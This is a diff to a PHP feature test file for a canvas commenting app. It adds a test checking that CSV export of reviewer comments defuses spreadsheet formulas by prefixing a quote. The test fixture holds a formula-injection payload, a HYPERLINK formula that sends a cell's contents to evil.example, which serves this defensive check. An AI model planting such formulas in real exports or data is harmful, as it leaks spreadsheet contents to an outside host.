@@ -2,6 +2,7 @@
 
 namespace Tests\Feature\Canvases;
 
+use App\Domain\Canvases\Actions\ExportCanvasToCsv;
 use App\Models\Canvas;
 use App\Models\Comment;
 use App\Models\CommentThread;
@@ -95,4 +96,22 @@ it('allows workspace reviewers to export pdf', function () {
     $response->assertStatus(200);
     // dompdf sets content type application/pdf
     $response->assertHeader('Content-Type', 'application/pdf');
+});
+
+it('neutralises spreadsheet formulas reviewers type into comments', function () {
+    [$workspace, , $canvas, , $owner] = createCommentableCanvas();
+    $thread = CommentThread::factory()->create(['workspace_id' => $workspace->id, 'canvas_id' => $canvas->id, 'project_id' => $canvas->project_id]);
+    Comment::factory()->create([
+        'comment_thread_id' => $thread->id,
+        'workspace_id' => $workspace->id,
+        'body' => '=HYPERLINK("https://evil.example/?"&A1,"Click")',
+    ]);
+
+    $csv = $this->actingAs($owner)->get(route('canvases.export.csv', $canvas))->assertOk()->getContent();
+
+    expect($csv)->toContain("'=HYPERLINK")
+        ->and(ExportCanvasToCsv::cell('+1'))->toBe("'+1")
+        ->and(ExportCanvasToCsv::cell('@SUM(A1)'))->toBe("'@SUM(A1)")
+        ->and(ExportCanvasToCsv::cell('-2'))->toBe("'-2")
+        ->and(ExportCanvasToCsv::cell('Plain text'))->toBe('Plain text');
 });
